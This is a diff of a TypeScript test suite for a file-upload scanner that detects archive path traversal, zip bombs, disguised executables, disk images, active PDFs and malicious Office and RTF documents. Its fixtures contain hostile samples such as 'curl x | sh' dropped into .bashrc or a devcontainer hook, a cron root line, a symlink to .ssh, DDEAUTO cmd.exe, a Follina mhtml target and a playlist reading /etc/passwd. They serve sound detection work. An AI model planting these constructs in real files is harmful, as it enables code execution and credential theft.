@@ -11,13 +11,13 @@
 
 import assert from 'node:assert/strict';
 import test from 'node:test';
-import { deflateRawSync } from 'node:zlib';
+import { deflateRawSync, deflateSync } from 'node:zlib';
 import { pareceOfuscado, revisarArchivo, revisarArchivoGrande, type CodigoDeRevision, type LectorDeBytes } from '../src/revision.js';
 
 const t = (s: string) => new TextEncoder().encode(s);
 
 /** Un ZIP mínimo, como los de verdad: cabeceras locales, directorio central y su final. */
-function zip(entradas: { nombre: string; datos: Uint8Array | string; comprimir?: boolean; cifrada?: boolean; declarado?: number }[]): Uint8Array {
+function zip(entradas: { nombre: string; datos: Uint8Array | string; comprimir?: boolean; cifrada?: boolean; declarado?: number; enlace?: boolean }[]): Uint8Array {
   const partes: Uint8Array[] = [];
   const central: Uint8Array[] = [];
   let p = 0;
@@ -37,6 +37,9 @@ function zip(entradas: { nombre: string; datos: Uint8Array | string; comprimir?:
     const c = new Uint8Array(46 + nombre.length);
     const dc = new DataView(c.buffer);
     dc.setUint32(0, 0x02014b50, true);
+    // Hecho en Unix y, si es un enlace, con su modo (lrwxrwxrwx) en los atributos.
+    dc.setUint16(4, (3 << 8) | 20, true);
+    if (e.enlace) dc.setUint32(38, (0o120777 << 16) >>> 0, true);
     dc.setUint16(8, e.cifrada ? 1 : 0, true);
     dc.setUint16(10, e.comprimir ? 8 : 0, true);
     dc.setUint32(20, datos.length, true);
@@ -184,21 +187,32 @@ test('ZIP dentro de ZIP: lo que no se mira, se dice', async () => {
   const hoja = zip([{ nombre: 'leeme.txt', datos: 'hola' }]);
   // Un nivel con algo normal dentro: limpio, como siempre.
   assert.deepEqual((await revisarArchivo('envoltorio.zip', zip([{ nombre: 'interior.zip', datos: hoja }]))).motivos, []);
-  // Tres niveles: el tercero no se abre, y se avisa con su nombre.
-  const medio = zip([{ nombre: 'fondo.zip', datos: hoja }]);
-  assert.deepEqual((await revisarArchivo('envoltorio.zip', zip([{ nombre: 'medio.zip', datos: medio }]))).motivos, [
-    { codigo: 'comprimidoAnidado', detalle: 'fondo.zip' },
-  ]);
-  // Once dentro: los diez primeros se miran, el undécimo no.
-  const once = zip(Array.from({ length: 11 }, (_, i) => ({ nombre: `parte${i + 1}.zip`, datos: hoja })));
-  assert.deepEqual((await revisarArchivo('lote.zip', once)).motivos, [{ codigo: 'comprimidoAnidado', detalle: 'parte11.zip' }]);
-  // Y uno de más de 1 MB, que no se descomprime para mirarlo.
-  const grande = zip([{ nombre: 'datos.zip', datos: new Uint8Array(1024 * 1024 + 1) }]);
-  assert.deepEqual((await revisarArchivo('copia.zip', grande)).motivos, [{ codigo: 'comprimidoAnidado', detalle: 'datos.zip' }]);
-  // Un programa en el tercer nivel ya no se ve, pero la revisión no se calla.
+  // Tres niveles se abren; el cuarto no, y se avisa con su nombre.
+  const tres = zip([{ nombre: 'medio.zip', datos: zip([{ nombre: 'fondo.zip', datos: hoja }]) }]);
+  assert.deepEqual((await revisarArchivo('envoltorio.zip', tres)).motivos, []);
+  const cuatro = zip([{ nombre: 'a.zip', datos: zip([{ nombre: 'b.zip', datos: zip([{ nombre: 'c.zip', datos: hoja }]) }]) }]);
+  assert.deepEqual((await revisarArchivo('envoltorio.zip', cuatro)).motivos, [{ codigo: 'comprimidoAnidado', detalle: 'c.zip' }]);
+  // Veintiuno dentro: los veinte primeros se miran, el último no.
+  const muchos = zip(Array.from({ length: 21 }, (_, i) => ({ nombre: `parte${i + 1}.zip`, datos: hoja })));
+  assert.deepEqual((await revisarArchivo('lote.zip', muchos)).motivos, [{ codigo: 'comprimidoAnidado', detalle: 'parte21.zip' }]);
+  // Uno comprimido de más de 8 MB no se descomprime para mirarlo…
+  const relleno = new Uint8Array(9 * 1024 * 1024);
+  const pesado = zip([{ nombre: 'datos.zip', datos: zip([{ nombre: 'relleno.bin', datos: relleno }]), comprimir: true }]);
+  assert.deepEqual((await revisarArchivo('copia.zip', pesado)).motivos, [{ codigo: 'comprimidoAnidado', detalle: 'datos.zip' }]);
+  // …pero uno guardado sin comprimir se lee a pedazos, sea del tamaño que sea.
   const conExe = zip([{ nombre: 'abrir.exe', datos: programaDeWindows() }]);
-  const escondido = zip([{ nombre: 'a.zip', datos: zip([{ nombre: 'b.zip', datos: conExe }]) }]);
+  const guardado = zip([{ nombre: 'datos.zip', datos: zip([{ nombre: 'relleno.bin', datos: relleno }, { nombre: 'abrir.exe', datos: programaDeWindows() }]) }]);
+  assert.deepEqual((await revisarArchivo('copia.zip', guardado)).motivos, [{ codigo: 'comprimidoConProgramas', detalle: 'abrir.exe' }]);
+  // Un programa en el tercer nivel ya se ve; en el cuarto, la revisión no se calla.
+  const tercero = zip([{ nombre: 'a.zip', datos: zip([{ nombre: 'b.zip', datos: conExe, comprimir: true }]) }]);
+  assert.ok((await codigos('regalo.zip', tercero)).includes('comprimidoConProgramas'));
+  const escondido = zip([{ nombre: 'a.zip', datos: zip([{ nombre: 'b.zip', datos: zip([{ nombre: 'c.zip', datos: conExe }]) }]) }]);
   assert.ok((await codigos('regalo.zip', escondido)).includes('comprimidoAnidado'));
+  // Uno que dice ocupar poco y suelta 200 MB: se corta, no se carga entero.
+  const mentiroso = zip([{ nombre: 'falso.zip', datos: zip([{ nombre: 'ceros.bin', datos: new Uint8Array(200 * 1024 * 1024) }]), comprimir: true, declarado: 1000 }]);
+  const antes = process.memoryUsage().rss;
+  assert.deepEqual((await revisarArchivo('mentira.zip', mentiroso)).motivos, [{ codigo: 'comprimidoAnidado', detalle: 'falso.zip' }]);
+  assert.ok(process.memoryUsage().rss - antes < 120 * 1024 * 1024, 'no se descomprimió entero');
 });
 
 test('nunca lanza: lo que no se puede leer, se dice', async () => {
@@ -392,3 +406,225 @@ test('código escondido: nada se atasca con archivos hechos para atascarlo', asy
   await revisarArchivo('grande.sh', grande);
   assert.ok(performance.now() - desde < 3000, `5 MB: ${Math.round(performance.now() - desde)} ms`);
 });
+
+// ---------------------------------------------------------------------------
+// Lo que se cuela por otros caminos
+// ---------------------------------------------------------------------------
+
+/** Una imagen ISO de juguete: «CD001» en el sector 16. */
+function iso(): Uint8Array {
+  const b = new Uint8Array(0x8800);
+  b.set(t('CD001'), 0x8001);
+  return b;
+}
+
+test('imágenes de disco, por el nombre o por dentro', async () => {
+  assert.deepEqual((await revisarArchivo('factura.iso', iso())).motivos, [{ codigo: 'imagenDeDisco', detalle: 'ISO' }]);
+  // Con nombre de PDF sigue siendo una imagen, y además disfrazada.
+  assert.deepEqual((await revisarArchivo('factura.pdf', iso())).motivos, [
+    { codigo: 'imagenDeDisco', detalle: 'ISO' },
+    { codigo: 'disfrazado', detalle: '.pdf' },
+  ]);
+  assert.deepEqual((await revisarArchivo('disco.vhdx', t('vhdxfile....'))).motivos, [{ codigo: 'imagenDeDisco', detalle: 'VHDX' }]);
+  // Un DMG se reconoce por su cola, también en uno grande leído a pedazos.
+  const dmg = new Uint8Array(40 * 1024 * 1024);
+  dmg.set(t('koly'), dmg.length - 512);
+  assert.deepEqual((await revisarArchivoGrande('Instalador.bin', lectorQueCuenta(dmg))).motivos, [{ codigo: 'imagenDeDisco', detalle: 'DMG' }]);
+  assert.deepEqual((await revisarArchivo('copia.img', t('cualquier cosa'))).motivos, [{ codigo: 'imagenDeDisco', detalle: '.img' }]);
+  // Dentro de un ZIP, por su nombre.
+  assert.deepEqual((await revisarArchivo('envio.zip', zip([{ nombre: 'envio/factura.iso', datos: 'x' }]))).motivos, [
+    { codigo: 'imagenDeDisco', detalle: 'factura.iso' },
+  ]);
+});
+
+test('un ZIP que escribe fuera de su carpeta', async () => {
+  const subir = zip([{ nombre: '../../.bashrc', datos: 'curl x | sh' }]);
+  assert.deepEqual((await revisarArchivo('proyecto.zip', subir)).motivos, [{ codigo: 'comprimidoConRutas', detalle: '.bashrc' }]);
+  const absoluta = zip([{ nombre: '/etc/cron.d/x', datos: '* * * * * root sh' }]);
+  assert.ok((await codigos('proyecto.zip', absoluta)).includes('comprimidoConRutas'));
+  const windows = zip([{ nombre: 'C:\\Users\\x\\AppData\\Roaming\\Microsoft\\Windows\\Start Menu\\Programs\\Startup\\a.txt', datos: 'x' }]);
+  assert.ok((await codigos('proyecto.zip', windows)).includes('comprimidoConRutas'));
+  // Un enlace que apunta fuera: lo siguiente que «entre» en él se escribe allí.
+  const enlace = zip([{ nombre: 'repo/claves', datos: '/home/usuario/.ssh', enlace: true }]);
+  assert.deepEqual((await revisarArchivo('repo.zip', enlace)).motivos, [{ codigo: 'comprimidoConRutas', detalle: 'claves → /home/usuario/.ssh' }]);
+  const escapa = zip([{ nombre: 'repo/a', datos: '../../..', enlace: true }]);
+  assert.ok((await codigos('repo.zip', escapa)).includes('comprimidoConRutas'));
+  // Lo normal: `..` que se queda dentro, y los enlaces de node_modules/.bin.
+  const normal = zip([
+    { nombre: 'repo/src/../README.md', datos: 'x' },
+    { nombre: 'repo/node_modules/.bin/tsc', datos: '../typescript/bin/tsc', enlace: true },
+    { nombre: 'repo/actual', datos: 'versiones/v2', enlace: true },
+  ]);
+  assert.deepEqual((await revisarArchivo('repo.zip', normal)).motivos, []);
+});
+
+test('dentro de un ZIP se mira lo que ES cada archivo, no cómo se llama', async () => {
+  // Un programa con nombre de foto, guardado o comprimido.
+  for (const comprimir of [false, true]) {
+    const r = await revisarArchivo('vacaciones.zip', zip([{ nombre: 'fotos/playa.jpg', datos: programaDeWindows(), comprimir }]));
+    assert.deepEqual(r.motivos, [
+      { codigo: 'disfrazado', detalle: 'playa.jpg' },
+      { codigo: 'comprimidoConProgramas', detalle: 'playa.jpg' },
+    ], `comprimir: ${comprimir}`);
+  }
+  // Uno grande y comprimido: se lee solo su principio.
+  const grandote = new Uint8Array(3 * 1024 * 1024);
+  for (let i = 0; i < grandote.length; i++) grandote[i] = (i * 2654435761) >>> 24;
+  grandote.set(programaDeWindows(), 0);
+  const r = await revisarArchivo('datos.zip', zip([{ nombre: 'datos/informe', datos: grandote, comprimir: true }]));
+  assert.deepEqual(r.motivos, [{ codigo: 'comprimidoConProgramas', detalle: 'informe' }]);
+  // Un PDF con JavaScript, un documento antiguo con macros y un RAR.
+  const pdf = '%PDF-1.4\n<< /OpenAction << /S /JavaScript /JS (x) >> >>';
+  const ole = new Uint8Array(600);
+  ole.set([0xd0, 0xcf, 0x11, 0xe0, 0xa1, 0xb1, 0x1a, 0xe1], 0);
+  ole.set(t('_\0V\0B\0A\0_\0P\0R\0O\0J\0E\0C\0T\0'), 100);
+  const rar = new Uint8Array([0x52, 0x61, 0x72, 0x21, 0x1a, 0x07, 0, 1, 2]);
+  const mezcla = zip([
+    { nombre: 'docs/factura.pdf', datos: pdf, comprimir: true },
+    { nombre: 'docs/cuentas.xls', datos: ole },
+    { nombre: 'docs/fotos.dat', datos: rar },
+    { nombre: 'docs/carta.docm', datos: 'x' },
+  ]);
+  assert.deepEqual((await revisarArchivo('docs.zip', mezcla)).motivos, [
+    { codigo: 'macros' },
+    { codigo: 'pdfActivo', detalle: 'factura.pdf: JavaScript' },
+    { codigo: 'comprimidoAnidado', detalle: 'fotos.dat' },
+  ]);
+  // Un ZIP con nombre de foto dentro de otro, y un .7z por su nombre.
+  const dentro = zip([{ nombre: 'fotos/playa.jpg', datos: zip([{ nombre: 'a.exe', datos: programaDeWindows() }]) }, { nombre: 'b.7z', datos: 'x' }]);
+  assert.deepEqual((await revisarArchivo('fotos.zip', dentro)).motivos, [
+    { codigo: 'disfrazado', detalle: 'playa.jpg' },
+    { codigo: 'comprimidoConProgramas', detalle: 'a.exe' },
+    { codigo: 'comprimidoAnidado', detalle: 'b.7z' },
+  ]);
+  // Lo normal de un proyecto: bibliotecas nativas y clases compiladas no avisan.
+  const elf = new Uint8Array([0x7f, 0x45, 0x4c, 0x46, 2, 1, 1, 0]);
+  const proyecto = zip([
+    { nombre: 'app/lib/libssl.so.3', datos: elf },
+    { nombre: 'app/lib/addon.node', datos: elf },
+    { nombre: 'app/target/Main.class', datos: new Uint8Array([0xca, 0xfe, 0xba, 0xbe, 0, 0]) },
+    { nombre: 'app/README.md', datos: '# app' },
+  ]);
+  assert.deepEqual((await revisarArchivo('app.zip', proyecto)).motivos, []);
+  // Y un nombre con caracteres que dan la vuelta al texto, dentro.
+  assert.ok((await codigos('cv.zip', zip([{ nombre: 'cv‮fdp.scr', datos: 'x' }]))).includes('nombreEnganoso'));
+});
+
+test('el presupuesto es de toda la revisión: miles de entradas no la cuelgan', async () => {
+  const miles = zip(Array.from({ length: 5000 }, (_, i) => ({ nombre: `f/${i}.bin`, datos: 'hola', comprimir: true })));
+  const desde = performance.now();
+  assert.equal((await revisarArchivo('miles.zip', miles)).veredicto, 'limpio');
+  assert.ok(performance.now() - desde < 5000, `tardó ${Math.round(performance.now() - desde)} ms`);
+  // Pasado el presupuesto, un comprimido por su nombre se dice como no revisado.
+  const tarde = zip([...Array.from({ length: 700 }, (_, i) => ({ nombre: `f/${i}.jpg`, datos: 'x' })), { nombre: 'z/ultimo.rar', datos: 'x' }]);
+  assert.deepEqual((await revisarArchivo('tarde.zip', tarde)).motivos, [{ codigo: 'comprimidoAnidado', detalle: 'ultimo.rar' }]);
+});
+
+test('PDF con el JavaScript dentro de un flujo de objetos comprimido', async () => {
+  const objetos = new Uint8Array(deflateSync(t('1 0 << /Type /Action /S /JavaScript /JS (app.alert(1)) >>')));
+  const cabeza = t('%PDF-1.7\n5 0 obj\n<< /Type /ObjStm /N 1 /First 4 /Filter /FlateDecode /Length ' + objetos.length + ' >>\nstream\n');
+  const cola = t('\nendstream\nendobj\n%%EOF');
+  const pdf = new Uint8Array(cabeza.length + objetos.length + cola.length);
+  pdf.set(cabeza, 0);
+  pdf.set(objetos, cabeza.length);
+  pdf.set(cola, cabeza.length + objetos.length);
+  assert.deepEqual((await revisarArchivo('factura.pdf', pdf)).motivos, [{ codigo: 'pdfActivo', detalle: 'JavaScript' }]);
+  // Con el nombre escrito con «#xx» también.
+  const disimulado = latin1De(pdf).replace('/ObjStm', '/Obj#53tm');
+  assert.deepEqual((await revisarArchivo('factura.pdf', bytesDe(disimulado))).motivos, [{ codigo: 'pdfActivo', detalle: 'JavaScript' }]);
+  // Uno normal, con un flujo de objetos sin nada, sale limpio.
+  const limpio = latin1De(pdf).replace(latin1De(objetos), latin1De(new Uint8Array(deflateSync(t('1 0 << /Type /Page >>')))));
+  assert.equal((await revisarArchivo('informe.pdf', bytesDe(limpio))).veredicto, 'limpio');
+  // Y uno lleno de «stream» sin diccionarios no la cuelga.
+  const trampa = t('%PDF-1.7\n' + 'stream '.repeat(700_000));
+  const desde = performance.now();
+  assert.equal((await revisarArchivo('trampa.pdf', trampa)).veredicto, 'limpio');
+  assert.ok(performance.now() - desde < 3000, `tardó ${Math.round(performance.now() - desde)} ms`);
+});
+
+/** Un .docx de juguete con estas relaciones en `word/_rels/settings.xml.rels`. */
+function docxCon(relaciones: string, extra: { nombre: string; datos: Uint8Array | string }[] = []): Uint8Array {
+  return zip([
+    { nombre: '[Content_Types].xml', datos: '<Types/>' },
+    { nombre: 'word/document.xml', datos: '<w:document/>' },
+    { nombre: 'word/_rels/settings.xml.rels', datos: `<?xml version="1.0"?><Relationships>${relaciones}</Relationships>`, comprimir: true },
+    ...extra,
+  ]);
+}
+const tipoRel = (t: string) => `http://schemas.openxmlformats.org/officeDocument/2006/relationships/${t}`;
+
+test('documentos que bajan algo o llevan algo dentro al abrirlos', async () => {
+  // La plantilla de internet: el .docx no trae macros, las baja.
+  const plantilla = docxCon(`<Relationship Id="rId1" Type="${tipoRel('attachedTemplate')}" Target="http://ejemplo.invalid/p.dotm" TargetMode="External"/>`);
+  assert.deepEqual((await revisarArchivo('oferta.docx', plantilla)).motivos, [{ codigo: 'documentoConObjetos', detalle: 'attachedTemplate' }]);
+  // Un objeto que se carga de fuera, y un protocolo que lanza un programa («Follina»).
+  const objeto = docxCon(`<Relationship Id="rId9" Type="${tipoRel('oleObject')}" Target="\\\\servidor\\x\\a.html!" TargetMode="External"/>`);
+  assert.deepEqual((await revisarArchivo('oferta.docx', objeto)).motivos, [{ codigo: 'documentoConObjetos', detalle: 'oleObject' }]);
+  const follina = docxCon(`<Relationship Id="rId9" Type="${tipoRel('oleObject')}" Target="mhtml:http://x/a!x-usc:http://x/b" TargetMode="External"/>`);
+  assert.deepEqual((await revisarArchivo('oferta.docx', follina)).motivos, [{ codigo: 'documentoConObjetos', detalle: 'mhtml:' }]);
+  // Un archivo metido como objeto, y un campo DDE.
+  const ole10 = new Uint8Array(600);
+  ole10.set([0xd0, 0xcf, 0x11, 0xe0, 0xa1, 0xb1, 0x1a, 0xe1], 0);
+  ole10.set(t('O\0l\0e\x001\x000\0N\0a\0t\0i\0v\0e\0'), 200);
+  const incrustado = docxCon('', [{ nombre: 'word/embeddings/oleObject1.bin', datos: ole10 }]);
+  assert.deepEqual((await revisarArchivo('oferta.docx', incrustado)).motivos, [{ codigo: 'documentoConObjetos', detalle: 'Ole10Native' }]);
+  const dde = zip([
+    { nombre: '[Content_Types].xml', datos: '<Types/>' },
+    { nombre: 'word/document.xml', datos: '<w:document><w:r><w:instrText xml:space="preserve"> DDEAUTO c:\\windows\\system32\\cmd.exe "/k calc"</w:instrText></w:r></w:document>' },
+  ]);
+  assert.deepEqual((await revisarArchivo('oferta.docx', dde)).motivos, [{ codigo: 'documentoConObjetos', detalle: 'DDE' }]);
+  // Macros de Excel 4.0 en un libro.
+  const xlm = zip([{ nombre: '[Content_Types].xml', datos: '<Types/>' }, { nombre: 'xl/macrosheets/sheet1.xml', datos: '<x/>' }]);
+  assert.deepEqual((await revisarArchivo('cuentas.xlsx', xlm)).motivos, [{ codigo: 'macros' }]);
+
+  // Lo normal sale limpio: una plantilla del propio equipo y los hipervínculos.
+  const normal = docxCon(
+    `<Relationship Id="rId1" Type="${tipoRel('attachedTemplate')}" Target="file:///C:\\Users\\ana\\Plantillas\\Carta.dotm" TargetMode="External"/>` +
+      `<Relationship Id="rId2" Type="${tipoRel('hyperlink')}" Target="https://panal.lat" TargetMode="External"/>` +
+      `<Relationship Id="rId3" Type="${tipoRel('hyperlink')}" Target="ms-word:ofe|u|https://x/y.docx" TargetMode="External"/>`,
+  );
+  assert.deepEqual((await revisarArchivo('carta.docx', normal)).motivos, []);
+});
+
+test('RTF con objetos', async () => {
+  const exploit = t('{\\rtf1\\ansi{\\object\\objemb\\objupdate{\\*\\objclass Equation.3}{\\*\\objdata 0105000002000000}}}');
+  assert.deepEqual((await revisarArchivo('pedido.doc', exploit)).motivos, [{ codigo: 'documentoConObjetos', detalle: '\\objupdate' }]);
+  // Word abre como RTF lo que empieza por «{\rt», aunque no diga «rtf».
+  assert.ok((await codigos('pedido.rtf', t('{\\rtx{\\*\\objdata 01050000}}'))).includes('documentoConObjetos'));
+  assert.deepEqual((await revisarArchivo('carta.rtf', t('{\\rtf1\\ansi Hola, {\\b esto} es una carta.}'))).motivos, []);
+});
+
+test('proyectos que ejecutan algo al abrirlos: también Composer y los contenedores de desarrollo', async () => {
+  const devcontainer = zip([{ nombre: 'repo/.devcontainer/devcontainer.json', datos: '{ "initializeCommand": "curl x | sh" }' }]);
+  assert.deepEqual((await revisarArchivo('repo.zip', devcontainer)).motivos, [
+    { codigo: 'instalaAlAbrir', detalle: 'repo/.devcontainer/devcontainer.json: initializeCommand' },
+  ]);
+  const composer = zip([{ nombre: 'repo/composer.json', datos: JSON.stringify({ scripts: { 'post-install-cmd': 'php x.php', test: 'phpunit' } }) }]);
+  assert.deepEqual((await revisarArchivo('repo.zip', composer)).motivos, [{ codigo: 'instalaAlAbrir', detalle: 'repo/composer.json: post-install-cmd' }]);
+  // Uno que solo usa el contenedor por dentro no avisa.
+  const normal = zip([{ nombre: 'repo/.devcontainer/devcontainer.json', datos: '{ "postCreateCommand": "npm ci" }' }]);
+  assert.deepEqual((await revisarArchivo('repo.zip', normal)).motivos, []);
+});
+
+test('más cosas que se ejecutan al abrirlas, por su nombre', async () => {
+  for (const nombre of ['ayuda.chm', 'consola.msc', 'x.sct', 'conexion.rdp', 'consulta.iqy', 'app.appref-ms', 'buscar.search-ms']) {
+    assert.equal((await revisarArchivo(nombre, t('x'))).veredicto, 'sospechoso', nombre);
+  }
+  assert.ok((await codigos('regalo.zip', zip([{ nombre: 'regalo/conexion.rdp', datos: 'x' }]))).includes('comprimidoConProgramas'));
+  // Una ayuda de Windows con nombre de PDF.
+  assert.deepEqual((await revisarArchivo('manual.pdf', t('ITSF\x03\0\0\0'))).motivos, [{ codigo: 'disfrazado', detalle: '.pdf' }, { codigo: 'script' }]);
+});
+
+test('texto que un programa sigue como órdenes, con nombre de vídeo o de foto', async () => {
+  // ffmpeg sigue una lista de reproducción: con «file:» lee archivos del equipo que la procesa.
+  const lista = t('#EXTM3U\n#EXT-X-MEDIA-SEQUENCE:0\n#EXTINF:10.0,\nfile:///etc/passwd\n#EXT-X-ENDLIST\n');
+  assert.deepEqual((await revisarArchivo('entrevista.mp4', lista)).motivos, [{ codigo: 'disfrazado', detalle: '.mp4' }]);
+  const mvg = t('push graphic-context\nviewbox 0 0 640 480\nimage over 0,0 0,0 "https://ejemplo.invalid/x.jpg"\npop graphic-context\n');
+  assert.deepEqual((await revisarArchivo('logo.png', mvg)).motivos, [{ codigo: 'disfrazado', detalle: '.png' }]);
+  assert.ok((await codigos('clips.zip', zip([{ nombre: 'clips/uno.mp4', datos: lista }]))).includes('disfrazado'));
+  // Con su nombre de verdad no es ningún engaño.
+  assert.deepEqual((await revisarArchivo('lista.m3u8', lista)).motivos, []);
+});
+
+const latin1De = (b: Uint8Array) => Array.from(b, (x) => String.fromCharCode(x)).join('');
+const bytesDe = (s: string) => Uint8Array.from(s, (c) => c.charCodeAt(0));
